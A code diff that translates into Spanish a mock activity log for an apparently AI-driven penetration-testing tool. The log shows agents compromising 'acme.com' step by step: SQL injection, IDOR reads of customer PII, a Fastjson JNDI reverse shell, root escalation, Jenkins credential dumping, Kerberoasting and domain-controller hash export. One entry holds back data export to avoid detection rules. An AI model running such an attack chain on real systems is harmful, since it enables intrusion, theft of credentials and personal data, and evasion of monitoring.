+      "Hechos recientes: work#2 usó Acme@2021 de faCreds para comprometer el backend de administración (i2 hecho) y obtener privilegios de administrador: g1 aceptado. La comprobación cuantitativa de g2 «leer datos sensibles de usuarios» muestra solo sondeo de interfaces (i3/i5) sin datos masivos; falla. Prohibir prove_goal, subir la prioridad para completar la extracción de datos.",
   },
   {
     seq: 1402,
@@ -1589,7 +1589,7 @@ export const activity: Activity[] = [
     tool_use_id: "p4-pg",
     summary: "prove_goal(g1, evidence=fa1)",
     detail:
-      "reason: i2 Use hard-coded password leaked on external network Acme@2021 Successfully logged into admin backend (Element-UI); admin privileges obtained, g1 achieved.",
+      "motivo: i2 usó la contraseña embebida filtrada en la red externa Acme@2021 y entró al backend de administración (Element-UI); se obtuvieron privilegios de administrador, g1 logrado.",
   },
   {
     seq: 1403,
@@ -1598,7 +1598,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "prove_goal",
     tool_use_id: "p4-pg",
-    summary: "goal g1 → met; Remaining unmet: g2",
+    summary: "objetivo g1 → cumplido; pendiente: g2",
   },
   {
     seq: 1404,
@@ -1606,7 +1606,7 @@ export const activity: Activity[] = [
     ts: T("2026-07-26T03:55:40Z"),
     kind: "thinking",
     summary:
-      "g2 Quantitative check: target ‘Read user sensitive data’ requires bulk user records. No “Successfully exported user data” finding; i3/i5 running without results: test fails. Do not mark as met; continue assigning intent to bridge the gap.",
+      "g2, comprobación cuantitativa: el objetivo «leer datos sensibles de usuarios» requiere registros masivos de usuarios. No hay ningún hallazgo «se exportaron datos de usuarios con éxito»; i3/i5 en marcha sin resultados: la prueba falla. No marcar como cumplido; seguir asignando intención para cerrar la brecha.",
   },
   {
     seq: 1405,
@@ -1615,9 +1615,9 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "add_intent",
     tool_use_id: "p4-ai",
-    summary: "add_intent × 2 (Converge g2 data collection and raise its priority.)",
+    summary: "add_intent × 2 (converger la recolección de datos de g2 y subir su prioridad).",
     detail:
-      "intents=[\n  { summary: 'Logged into admin backend, enumerated user management/export interfaces and batch retrieved user sensitive fields', asset_ids: [admin], parent_ids: [fa1], priority: 9 },\n  { summary: 'api.acme.com order IDOR iterated order_id to batch retrieve user orders/PII', asset_ids: [api], parent_ids: [fa2], priority: 9 },\n]\nNote: i3/i5 are already running; this round uses more precise data retrieval descriptions + raises priority (→9) for added emphasis, without assigning duplicate synonymous intents.",
+      "intents=[\n  { summary: 'Se entró al backend de administración, se enumeraron las interfaces de gestión/exportación de usuarios y se obtuvieron en lote campos sensibles de usuarios', asset_ids: [admin], parent_ids: [fa1], priority: 9 },\n  { summary: 'IDOR en los pedidos de api.acme.com: se iteró order_id para obtener en lote pedidos/PII de usuarios', asset_ids: [api], parent_ids: [fa2], priority: 9 },\n]\nNota: i3/i5 ya están en marcha; esta ronda usa descripciones de obtención de datos más precisas y sube la prioridad (→9) para dar énfasis, sin asignar intenciones sinónimas duplicadas.",
   },
   {
     seq: 1406,
@@ -1626,7 +1626,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "add_intent",
     tool_use_id: "p4-ai",
-    summary: "2 intents updated → ids=[i3, i5](priority raised to 9; description refined to 'batch data collection')",
+    summary: "2 intenciones actualizadas → ids=[i3, i5] (prioridad subida a 9; descripción afinada a 'recolección de datos en lote')",
   },
   {
     seq: 1407,
@@ -1634,7 +1634,7 @@ export const activity: Activity[] = [
     ts: T("2026-07-26T03:55:58Z"),
     kind: "text",
     summary:
-      "g1 Achieved (3/4 met: g1, g3, g4). g2 requires quantitative acceptance; backend entry alone isn’t enough; must obtain batch user data. i3/i5 set to priority 9 with data-collection intent; await worker response to finish task.",
+      "g1 logrado (3/4 cumplidos: g1, g3, g4). g2 requiere aceptación cuantitativa; entrar al backend no basta; hay que obtener datos masivos de usuarios. i3/i5 con prioridad 9 e intención de recolección de datos; esperar la respuesta del worker para cerrar la tarea.",
   },
 
   // work#1 · i1 enumeración de subdominios y escaneo de puertos (done)
@@ -1644,7 +1644,7 @@ export const activity: Activity[] = [
     intent_id: "i1",
     ts: T("2026-07-24T09:20:00Z"),
     kind: "thinking",
-    summary: "First perform passive subdomain reconnaissance, then conduct port/service detection on live hosts.",
+    summary: "Primero hacer reconocimiento pasivo de subdominios y luego detección de puertos/servicios en los hosts activos.",
   },
   {
     seq: 11,
@@ -1665,8 +1665,8 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t11",
     summary:
-      "www.acme.com [200] Acme Corp\nadmin.acme.com [200] Acme Admin Log in\napi.acme.com [401]\nshop.acme.com [200]\nvpn.acme.com [200]",
-    detail: "5 Live subdomains, with admin as the backend login page.",
+      "www.acme.com [200] Acme Corp\nadmin.acme.com [200] inicio de sesión del panel de Acme\napi.acme.com [401]\nshop.acme.com [200]\nvpn.acme.com [200]",
+    detail: "5 subdominios activos, con admin como página de inicio de sesión del backend.",
   },
   {
     seq: 13,
@@ -1707,7 +1707,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "upsert_asset",
     tool_use_id: "t13",
-    summary: "6 assets upserted",
+    summary: "6 activos actualizados",
   },
   {
     seq: 17,
@@ -1715,7 +1715,7 @@ export const activity: Activity[] = [
     intent_id: "i1",
     ts: T("2026-07-24T09:40:00Z"),
     kind: "result",
-    summary: "Asset reconnaissance completed; backend admin.acme.com found, return diagram.",
+    summary: "Reconocimiento de activos completado; se encontró el backend admin.acme.com, se devuelve el diagrama.",
     input_tokens: 96000,
     output_tokens: 6100,
     cache_read_tokens: 61000,
@@ -1729,7 +1729,7 @@ export const activity: Activity[] = [
     intent_id: "i2",
     ts: T("2026-07-26T03:31:00Z"),
     kind: "thinking",
-    summary: "Backend uses Element-UI; login API has no captcha or rate limiting. Try default credential list first, then dictionary.",
+    summary: "El backend usa Element-UI; la API de inicio de sesión no tiene captcha ni límite de intentos. Probar primero la lista de credenciales por defecto y luego el diccionario.",
   },
   {
     seq: 21,
@@ -1750,7 +1750,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t21",
     summary: "401",
-    detail: "admin/admin Failed.",
+    detail: "admin/admin falló.",
   },
   {
     seq: 23,
@@ -1771,7 +1771,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t22",
     summary: "HTTP/1.1 302 Found\nSet-Cookie: session=eyJ…; HttpOnly\nLocation: /dashboard",
-    detail: "admin/admin123 Login successful, session obtained cookie.",
+    detail: "admin/admin123: inicio de sesión exitoso, se obtuvo la cookie de sesión.",
   },
   {
     seq: 25,
@@ -1791,8 +1791,8 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "t23",
-    summary: "<title>Acme Admin · Console",
-    detail: "Confirm entered admin console.",
+    summary: "<title>Acme Admin · Consola",
+    detail: "Se confirmó la entrada a la consola de administración.",
   },
   {
     seq: 27,
@@ -1802,7 +1802,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "report_finding",
     tool_use_id: "t24",
-    summary: "report_finding(Default Credentials, high)",
+    summary: "report_finding(Credenciales por defecto, alta)",
   },
   {
     seq: 28,
@@ -1812,7 +1812,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "report_finding",
     tool_use_id: "t24",
-    summary: "finding f-6 Recorded and connected to target g1 (proves)",
+    summary: "hallazgo f-6 registrado y conectado al objetivo g1 (lo demuestra)",
   },
   {
     seq: 29,
@@ -1820,7 +1820,7 @@ export const activity: Activity[] = [
     intent_id: "i2",
     ts: T("2026-07-26T03:50:00Z"),
     kind: "result",
-    summary: "Confirm default admin password, target①Achieved.",
+    summary: "Se confirmó la contraseña de administrador por defecto, objetivo ① logrado.",
     input_tokens: 72000,
     output_tokens: 4800,
     cache_read_tokens: 48000,
@@ -1834,7 +1834,7 @@ export const activity: Activity[] = [
     intent_id: "i4",
     ts: T("2026-07-25T22:01:00Z"),
     kind: "thinking",
-    summary: "search?q= On result page, concatenate q into title; manually add single quotes to see error.",
+    summary: "search?q=: en la página de resultados se concatena q en el título; agregar comillas simples a mano para ver el error.",
   },
   {
     seq: 41,
@@ -1854,8 +1854,8 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "t41",
-    summary: "Unclosed quotation mark ... near '1'.",
-    detail: "MSSQL Error-based injection indicator.",
+    summary: "Comilla sin cerrar ... cerca de '1'.",
+    detail: "Indicador de inyección basada en errores de MSSQL.",
   },
   {
     seq: 43,
@@ -1876,8 +1876,8 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t42",
     summary:
-      "Parameter: q (GET) — error-based, MSSQL\navailable databases [4]: acme_prod, information_schema, master, tempdb",
-    detail: "Confirm injectable, enumerated 4 libraries.",
+      "Parámetro: q (GET) — basada en errores, MSSQL\nbases de datos disponibles [4]: acme_prod, information_schema, master, tempdb",
+    detail: "Se confirmó que es inyectable, se enumeraron 4 bases de datos.",
   },
   {
     seq: 45,
@@ -1887,7 +1887,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "report_finding",
     tool_use_id: "t43",
-    summary: "report_finding(SQL Injection, high)",
+    summary: "report_finding(Inyección SQL, alta)",
   },
   {
     seq: 46,
@@ -1905,7 +1905,7 @@ export const activity: Activity[] = [
     intent_id: "i4",
     ts: T("2026-07-26T01:20:00Z"),
     kind: "result",
-    summary: "SQL Injection Confirmation.",
+    summary: "Confirmación de la inyección SQL.",
     input_tokens: 118000,
     output_tokens: 7400,
     cache_read_tokens: 82000,
@@ -1919,7 +1919,7 @@ export const activity: Activity[] = [
     intent_id: "i5",
     ts: T("2026-07-26T02:31:00Z"),
     kind: "thinking",
-    summary: "/v1/orders?id= Numeric auto-increment ID, typical IDOR scenario. Retrieve own order, then modify ID to see if others can be accessed.",
+    summary: "/v1/orders?id=: ID numérico autoincremental, escenario típico de IDOR. Pedir el pedido propio y luego cambiar el ID para ver si se accede a otros.",
   },
   {
     seq: 51,
@@ -1940,7 +1940,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t51",
     summary: '{ "order_id":1001, "user_id":42, "amount":299 }',
-    detail: "Own order (normal).",
+    detail: "Pedido propio (normal).",
   },
   {
     seq: 53,
@@ -1960,8 +1960,8 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "t52",
-    summary: '{ "order_id":1002, "user_id":77, "amount":1299, "phone":"138****6021", "address":"Chaoyang District, Beijing ****" }',
-    detail: "Unauthorized read of others' orders (including phone/address), no ownership check.",
+    summary: '{ "order_id":1002, "user_id":77, "amount":1299, "phone":"138****6021", "address":"Distrito de Chaoyang, Beijing ****" }',
+    detail: "Lectura no autorizada de pedidos de otros (con teléfono/dirección), sin comprobar la propiedad.",
   },
   {
     seq: 55,
@@ -1989,7 +1989,7 @@ export const activity: Activity[] = [
     intent_id: "i5",
     ts: T("2026-07-26T03:58:10Z"),
     kind: "thinking",
-    summary: "Batch iterating ID range to assess potential over-privileged data volume (no export yet to avoid detection rules).",
+    summary: "Iterando en lote un rango de IDs para estimar el volumen de datos accesible por privilegios excesivos (sin exportar aún, para no activar reglas de detección).",
   },
 
   // work#3 · i3 enumeración de las API de usuarios del panel de administración (running)
@@ -1999,7 +1999,7 @@ export const activity: Activity[] = [
     intent_id: "i3",
     ts: T("2026-07-26T03:56:00Z"),
     kind: "thinking",
-    summary: "Existing admin session, enumerate management APIs to locate bulk export of sensitive user data (target②).",
+    summary: "Con la sesión de administrador existente, enumerar las API de gestión para ubicar la exportación masiva de datos sensibles de usuarios (objetivo ②).",
   },
   {
     seq: 61,
@@ -2020,7 +2020,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t61",
     summary: '{ "total": 12840, "items": [ { "id":1, "email":"a***@acme.com", "phone":"139****" } ] }',
-    detail: "Management API returns all users (email/phone) paginated, ~12.8k entries.",
+    detail: "La API de gestión devuelve todos los usuarios (correo/teléfono) paginados, ~12,8k entradas.",
   },
   {
     seq: 63,
@@ -2028,7 +2028,7 @@ export const activity: Activity[] = [
     intent_id: "i3",
     ts: T("2026-07-26T03:58:20Z"),
     kind: "thinking",
-    summary: "Confirmed bulk user data read endpoint; export triggers destructive/leak rule, submitted for interception approval awaiting release.",
+    summary: "Se confirmó el endpoint de lectura masiva de datos de usuarios; exportar activa la regla de destrucción/fuga, enviado a aprobación de intercepción a la espera de autorización.",
   },
 
   // workG · ig filtración de código fuente por .git y credenciales en el código (done)
@@ -2038,7 +2038,7 @@ export const activity: Activity[] = [
     intent_id: "ig",
     ts: T("2026-07-25T20:26:00Z"),
     kind: "thinking",
-    summary: "robots.txt Reference to /.git: first check if directory is downloadable; source code enables white-box search for injection points and hard-coded keys.",
+    summary: "robots.txt menciona /.git: primero revisar si el directorio es descargable; el código fuente permite buscar puntos de inyección y claves embebidas en caja blanca.",
   },
   {
     seq: 311,
@@ -2059,7 +2059,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "tg1",
     summary: "200",
-    detail: ".git Directory publicly accessible.",
+    detail: "El directorio .git es de acceso público.",
   },
   {
     seq: 313,
@@ -2079,8 +2079,8 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "tg2",
-    summary: "Restore 214 files; HEAD=main. config.php / db.php pending.",
-    detail: "Full backend source code restored to /tmp/acme.",
+    summary: "Se restauraron 214 archivos; HEAD=main. config.php / db.php pendientes.",
+    detail: "Código fuente completo del backend restaurado en /tmp/acme.",
   },
   {
     seq: 315,
@@ -2101,7 +2101,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "tg3",
     summary: "$db_user='sa'; $db_pass='Acme@2021'; $db_host='10.10.10.30';",
-    detail: "Hard-coded DB credentials; host points to internal IP: marked as suspected internal shared credential.",
+    detail: "Credenciales de base de datos embebidas; el host apunta a una IP interna: marcado como presunta credencial compartida interna.",
   },
   {
     seq: 317,
@@ -2109,7 +2109,7 @@ export const activity: Activity[] = [
     intent_id: "ig",
     ts: T("2026-07-25T20:36:00Z"),
     kind: "result",
-    summary: "Source code leak + hard-coded DB credentials confirmed; credentials added to diagram for later internal reuse.",
+    summary: "Se confirmaron la fuga de código fuente y las credenciales de base de datos embebidas; las credenciales se agregan al diagrama para reutilizarlas luego en la red interna.",
     input_tokens: 88000,
     output_tokens: 5200,
     cache_read_tokens: 60000,
@@ -2123,7 +2123,7 @@ export const activity: Activity[] = [
     intent_id: "i6",
     ts: T("2026-07-25T14:22:00Z"),
     kind: "thinking",
-    summary: "shop.acme.com Self-developed e-commerce; fingerprint framework/component versions, then target known deserialization-vulnerable components.",
+    summary: "shop.acme.com: comercio electrónico propio; identificar las versiones del framework/componentes y luego apuntar a componentes con deserialización vulnerable conocida.",
   },
   {
     seq: 321,
@@ -2144,7 +2144,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t6a",
     summary: "X-Powered-By: Servlet\nSet-Cookie: JSESSIONID=...",
-    detail: "Java Tech stack includes /api/import endpoint JSON body.",
+    detail: "Pila Java; incluye el endpoint /api/import con cuerpo JSON.",
   },
   {
     seq: 323,
@@ -2165,8 +2165,8 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "t6b",
-    summary: "Error stack contains com.alibaba.fastjson.JSONException (1.2.24)",
-    detail: "Confirmed Fastjson 1.2.24: corresponds to JdbcRowSetImpl JNDI injection RCE.",
+    summary: "La pila de error contiene com.alibaba.fastjson.JSONException (1.2.24)",
+    detail: "Se confirmó Fastjson 1.2.24: corresponde a la inyección JNDI RCE de JdbcRowSetImpl.",
   },
   {
     seq: 325,
@@ -2174,7 +2174,7 @@ export const activity: Activity[] = [
     intent_id: "i6",
     ts: T("2026-07-25T14:40:00Z"),
     kind: "result",
-    summary: "Fingerprint matches Fastjson 1.2.24; deserialization RCE viable, handed over for exploit development.",
+    summary: "La huella coincide con Fastjson 1.2.24; el RCE por deserialización es viable, se pasa a desarrollar el exploit.",
     input_tokens: 64000,
     output_tokens: 4100,
     cache_read_tokens: 42000,
@@ -2188,7 +2188,7 @@ export const activity: Activity[] = [
     intent_id: "i7",
     ts: T("2026-07-25T15:12:00Z"),
     kind: "thinking",
-    summary: "Deploy malicious JNDI/LDAP service; shop performs callback to load payload, verify outbound via dnslog, then obtain reverse shell shell.",
+    summary: "Desplegar un servicio JNDI/LDAP malicioso; shop hace el callback para cargar la carga, verificar la salida con dnslog y luego obtener una shell inversa.",
   },
   {
     seq: 331,
@@ -2198,7 +2198,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t7a",
-    summary: "java -jar JNDIExploit.jar -i <vps> -l 1389 &  # Start LDAP/HTTP malicious service",
+    summary: "java -jar JNDIExploit.jar -i <vps> -l 1389 &  # Iniciar el servicio malicioso LDAP/HTTP",
   },
   {
     seq: 332,
@@ -2208,8 +2208,8 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "t7a",
-    summary: "LDAP Server started on 1389, HTTP on 8180",
-    detail: "Malicious service ready.",
+    summary: "Servidor LDAP iniciado en 1389, HTTP en 8180",
+    detail: "Servicio malicioso listo.",
   },
   {
     seq: 333,
@@ -2230,8 +2230,8 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "t7b",
-    summary: "LDAP Request received → Loading ReverseShell → nc Listening for incoming connection",
-    detail: "payload Trigger successful.",
+    summary: "Solicitud LDAP recibida → cargando ReverseShell → nc a la escucha de la conexión entrante",
+    detail: "carga disparada con éxito.",
   },
   {
     seq: 335,
@@ -2241,7 +2241,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t7c",
-    summary: "id; hostname -I  # In reverse shell, confirm identity and network segment",
+    summary: "id; hostname -I  # En la shell inversa, confirmar identidad y segmento de red",
   },
   {
     seq: 336,
@@ -2252,7 +2252,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t7c",
     summary: "uid=33(www-data) gid=33 groups=33\n10.0.20.15 10.10.10.15",
-    detail: "www-data@dmz-web01, Second NIC 10.10.10.x: inside DMZ but adjacent to internal network.",
+    detail: "www-data@dmz-web01, segunda tarjeta 10.10.10.x: dentro de la DMZ pero adyacente a la red interna.",
   },
   {
     seq: 337,
@@ -2262,7 +2262,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "report_finding",
     tool_use_id: "t7d",
-    summary: "report_finding(Deserialization RCE, high)",
+    summary: "report_finding(RCE por deserialización, alta)",
   },
   {
     seq: 338,
@@ -2270,7 +2270,7 @@ export const activity: Activity[] = [
     intent_id: "i7",
     ts: T("2026-07-25T15:40:00Z"),
     kind: "result",
-    summary: "Deserialization RCE yields www-data reverse shell, target③Foothold initially established.",
+    summary: "El RCE por deserialización da una shell inversa www-data, objetivo ③ punto de apoyo establecido.",
     input_tokens: 132000,
     output_tokens: 8600,
     cache_read_tokens: 90000,
@@ -2284,7 +2284,7 @@ export const activity: Activity[] = [
     intent_id: "i8",
     ts: T("2026-07-25T16:02:00Z"),
     kind: "thinking",
-    summary: "www-data Limited privileges; first gather local info for privilege escalation: sudo config, SUID binaries, kernel version.",
+    summary: "www-data: privilegios limitados; primero recolectar información local para la escalada: configuración de sudo, binarios SUID, versión del kernel.",
   },
   {
     seq: 341,
@@ -2304,8 +2304,8 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "t8a",
-    summary: "User www-data may run: (ALL) NOPASSWD: /usr/bin/python3",
-    detail: "sudo Python 3 whitelisted with passwordless sudo: immediate privilege escalation possible.",
+    summary: "El usuario www-data puede ejecutar: (ALL) NOPASSWD: /usr/bin/python3",
+    detail: "sudo: Python 3 en la lista blanca con sudo sin contraseña: escalada de privilegios inmediata posible.",
   },
   {
     seq: 343,
@@ -2326,7 +2326,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t8b",
     summary: "uid=0(root) gid=0(root) groups=0(root)",
-    detail: "Privilege escalated root.",
+    detail: "Privilegios escalados a root.",
   },
   {
     seq: 345,
@@ -2336,7 +2336,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "report_finding",
     tool_use_id: "t8c",
-    summary: "report_finding(Privilege Escalation, high)",
+    summary: "report_finding(Escalada de privilegios, alta)",
   },
   {
     seq: 346,
@@ -2344,7 +2344,7 @@ export const activity: Activity[] = [
     intent_id: "i8",
     ts: T("2026-07-25T16:20:00Z"),
     kind: "result",
-    summary: "Local root escalation complete, foothold solidified; preparing to pivot into internal network.",
+    summary: "Escalada local a root completada, punto de apoyo consolidado; preparando el pivote hacia la red interna.",
     input_tokens: 74000,
     output_tokens: 4700,
     cache_read_tokens: 50000,
@@ -2358,7 +2358,7 @@ export const activity: Activity[] = [
     intent_id: "i9",
     ts: T("2026-07-25T20:32:00Z"),
     kind: "thinking",
-    summary: "Foothold directly connects to 10.10.10.0/24; use fscan/internal scanning for host/port discovery, identify domain controller and high-value hosts.",
+    summary: "El punto de apoyo se conecta directamente a 10.10.10.0/24; usar fscan/escaneo interno para descubrir hosts/puertos e identificar el controlador de dominio y los hosts de alto valor.",
   },
   {
     seq: 351,
@@ -2379,7 +2379,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t9a",
     summary: "DC01(10.10.10.10) 88/389/445\nFS01(10.10.10.5) 445\nJENKINS(10.10.10.20) 8080",
-    detail: "Identified domain controller DC01, file server FS01, internal assets Jenkins.",
+    detail: "Se identificaron el controlador de dominio DC01, el servidor de archivos FS01 y el activo interno Jenkins.",
   },
   {
     seq: 353,
@@ -2387,7 +2387,7 @@ export const activity: Activity[] = [
     intent_id: "i9",
     ts: T("2026-07-25T21:00:00Z"),
     kind: "result",
-    summary: "Internal host discovery complete; three high-value targets added to map.",
+    summary: "Descubrimiento de hosts internos completado; tres objetivos de alto valor agregados al mapa.",
     input_tokens: 82000,
     output_tokens: 5100,
     cache_read_tokens: 56000,
@@ -2401,7 +2401,7 @@ export const activity: Activity[] = [
     intent_id: "i10",
     ts: T("2026-07-26T03:42:00Z"),
     kind: "thinking",
-    summary: "Source code leaked sa/Acme@2021 DB credential found; common enterprise password reuse. Perform password spraying against DC01/FS01/JENKINS.",
+    summary: "El código fuente filtró la credencial de base de datos sa/Acme@2021; es común la reutilización de contraseñas en la empresa. Hacer rociado de contraseñas contra DC01/FS01/JENKINS.",
   },
   {
     seq: 361,
@@ -2421,8 +2421,8 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "t10a",
-    summary: "FS01 [+] acme.local\\sa:Acme@2021 (Pwn3d!)\nDC01 [-] Authentication failed",
-    detail: "FS01 SA credential reuse succeeded with admin rights; DC01 unreachable.",
+    summary: "FS01 [+] acme.local\\sa:Acme@2021 (Pwn3d!)\nDC01 [-] Autenticación fallida",
+    detail: "FS01: la reutilización de la credencial SA funcionó con privilegios de administrador; DC01 inalcanzable.",
   },
   {
     seq: 363,
@@ -2430,7 +2430,7 @@ export const activity: Activity[] = [
     intent_id: "i10",
     ts: T("2026-07-26T03:50:00Z"),
     kind: "thinking",
-    summary: "FS01 Compromised, enumerating shared directories for additional credentials and sensitive files……",
+    summary: "FS01 comprometido, enumerando directorios compartidos en busca de más credenciales y archivos sensibles……",
   },
 
   // work#11 · i11 RCE sin autenticación en Jenkins (done)
@@ -2440,7 +2440,7 @@ export const activity: Activity[] = [
     intent_id: "i11",
     ts: T("2026-07-25T21:32:00Z"),
     kind: "thinking",
-    summary: "JENKINS 8080 Directly accessible; first check if /script console requires authentication.",
+    summary: "JENKINS 8080 accesible directamente; primero revisar si la consola /script pide autenticación.",
   },
   {
     seq: 371,
@@ -2461,7 +2461,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t11a",
     summary: "200",
-    detail: "Script Console Accessible without login.",
+    detail: "Consola de scripts accesible sin iniciar sesión.",
   },
   {
     seq: 373,
@@ -2482,7 +2482,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t11b",
     summary: "nt authority\\system",
-    detail: "Groovy Executed with SYSTEM privileges.",
+    detail: "Groovy ejecutado con privilegios SYSTEM.",
   },
   {
     seq: 375,
@@ -2492,7 +2492,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t11c",
-    summary: "curl -s -d 'script=...' http://10.10.10.20:8080/scriptText  # Export Jenkins credentials store",
+    summary: "curl -s -d 'script=...' http://10.10.10.20:8080/scriptText  # Exportar el almacén de credenciales de Jenkins",
   },
   {
     seq: 376,
@@ -2503,7 +2503,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t11c",
     summary: "acme\\svc_deploy : Deploy@Acme2024\nacme\\svc_build : Build#2023!",
-    detail: "Exported plaintext passwords of two domain service accounts.",
+    detail: "Se exportaron las contraseñas en texto plano de dos cuentas de servicio del dominio.",
   },
   {
     seq: 377,
@@ -2513,7 +2513,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "report_finding",
     tool_use_id: "t11d",
-    summary: "report_finding(Unauthenticated RCE, high)",
+    summary: "report_finding(RCE sin autenticación, alta)",
   },
   {
     seq: 378,
@@ -2521,7 +2521,7 @@ export const activity: Activity[] = [
     intent_id: "i11",
     ts: T("2026-07-25T21:50:00Z"),
     kind: "result",
-    summary: "Jenkins Unauthorized RCE confirmed; exported credentials of two domain service accounts.",
+    summary: "Jenkins: RCE sin autorización confirmado; se exportaron las credenciales de dos cuentas de servicio del dominio.",
     input_tokens: 96000,
     output_tokens: 6200,
     cache_read_tokens: 64000,
@@ -2535,7 +2535,7 @@ export const activity: Activity[] = [
     intent_id: "i12",
     ts: T("2026-07-25T22:42:00Z"),
     kind: "thinking",
-    summary: "Use svc_deploy credentials for domain auth, then GetUserSPNs to locate Kerberoastable service accounts TGS.",
+    summary: "Usar las credenciales de svc_deploy para autenticarse en el dominio y luego GetUserSPNs para ubicar cuentas de servicio con TGS vulnerables a Kerberoasting.",
   },
   {
     seq: 381,
@@ -2556,7 +2556,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t12a",
     summary: "svc_sql  MSSQLSvc/db01.acme.local:1433  $krb5tgs$23$*svc_sql$...",
-    detail: "Obtained TGS ticket for svc_sql (Kerberos RC4).",
+    detail: "Se obtuvo el ticket TGS de svc_sql (Kerberos RC4).",
   },
   {
     seq: 383,
@@ -2577,7 +2577,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t12b",
     summary: "$krb5tgs$23$*svc_sql$...:Sql@2020",
-    detail: "8 Password cracked within minutes Sql@2020.",
+    detail: "Contraseña descifrada en pocos minutos: Sql@2020.",
   },
   {
     seq: 385,
@@ -2595,7 +2595,7 @@ export const activity: Activity[] = [
     intent_id: "i12",
     ts: T("2026-07-25T23:20:00Z"),
     kind: "result",
-    summary: "Kerberoasting Cracked svc_sql password; added to map for domain controller attacks.",
+    summary: "Kerberoasting: se descifró la contraseña de svc_sql; agregada al mapa para los ataques al controlador de dominio.",
     input_tokens: 108000,
     output_tokens: 6800,
     cache_read_tokens: 72000,
@@ -2609,7 +2609,7 @@ export const activity: Activity[] = [
     intent_id: "i13",
     ts: T("2026-07-25T23:52:00Z"),
     kind: "thinking",
-    summary: "svc_deploy From Jenkins credentials store; check group membership: if in Domain Admins, direct access possible psexec DC01.",
+    summary: "svc_deploy: viene del almacén de credenciales de Jenkins; revisar su pertenencia a grupos: si está en los administradores de dominio, se puede entrar directamente con psexec a DC01.",
   },
   {
     seq: 391,
@@ -2630,7 +2630,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t13a",
     summary: "ACME\\Administrator\nACME\\svc_deploy",
-    detail: "svc_deploy Member of Domain Admins.",
+    detail: "svc_deploy es miembro de los administradores de dominio.",
   },
   {
     seq: 393,
@@ -2651,7 +2651,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t13b",
     summary: "C:\\Windows\\system32> whoami\nnt authority\\system",
-    detail: "Log into domain controller as SYSTEM DC01.",
+    detail: "Inicio de sesión en el controlador de dominio como SYSTEM: DC01.",
   },
   {
     seq: 395,
@@ -2672,7 +2672,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t13c",
     summary: "Administrator:500:aad3b435...:::  krbtgt:502:aad3b435...:::",
-    detail: "Exported full-domain NTLM hashes (including krbtgt); can forge golden tickets for persistent control.",
+    detail: "Se exportaron todos los hashes NTLM del dominio (incluido krbtgt); se pueden falsificar tickets dorados para persistir.",
   },
   {
     seq: 397,
@@ -2682,7 +2682,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "report_finding",
     tool_use_id: "t13d",
-    summary: "report_finding(Domain Compromise, high)",
+    summary: "report_finding(Compromiso del dominio, alta)",
   },
   {
     seq: 398,
@@ -2690,7 +2690,7 @@ export const activity: Activity[] = [
     intent_id: "i13",
     ts: T("2026-07-26T00:20:00Z"),
     kind: "result",
-    summary: "Domain controller DC01 compromised; secretsdump exported full-domain hashes, objective achieved.",
+    summary: "Controlador de dominio DC01 comprometido; secretsdump exportó los hashes de todo el dominio, objetivo logrado.",
     input_tokens: 144000,
     output_tokens: 9200,
     cache_read_tokens: 96000,
@@ -2698,30 +2698,30 @@ export const activity: Activity[] = [
   },
 
   // Agente principal (conversación con intervención humana)
-  { seq: 70, worker: "mainagent", ts: T("2026-07-26T03:18:00Z"), kind: "user", summary: "Determine initial entry point for backend?" },
+  { seq: 70, worker: "mainagent", ts: T("2026-07-26T03:18:00Z"), kind: "user", summary: "¿Determinar el punto de entrada inicial del backend?" },
   {
     seq: 71,
     worker: "mainagent",
